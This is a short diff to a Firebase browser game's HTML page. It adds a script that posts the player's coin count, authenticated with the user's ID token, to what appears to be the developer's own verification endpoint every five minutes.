@@ -6499,4 +6499,13 @@ let pic=0,kapak=0;const t=setInterval(()=>{try{if(!window.firebase||!firebase.au
    if(b===undefined){big.set(u,"");firebase.database().ref("picbig/"+id).get().then(s=>{const v=s.val();big.set(u,typeof v==="string"&&v.indexOf("data:image/")===0?v:u)}).catch(()=>big.delete(u))}})
  }catch(e){}},600)})();
 </script>
+<script id="cuzdankopya">
+/* test: altının kopyasını sunucuya yazar; oyunu değiştirmez, hata olursa sessiz geçer */
+(function(){let son=null,mesgul=false;
+async function yolla(){try{const u=window.firebase&&firebase.auth&&firebase.auth().currentUser;
+if(mesgul||!u||!S||!S.id)return;const c=Math.floor(Number(S.coins));if(!Number.isSafeInteger(c)||c<0||c===son)return;mesgul=true;
+const r=await fetch("https://oyun-dogrulama.halilibrahim00611.workers.dev",{method:"POST",headers:{"Content-Type":"application/json",Authorization:"Bearer "+await u.getIdToken()},body:JSON.stringify({coins:c})});
+if(r.ok)son=c}catch(e){}mesgul=false}
+setTimeout(yolla,15000);setInterval(yolla,300000)})();
+</script>
 </body></html>
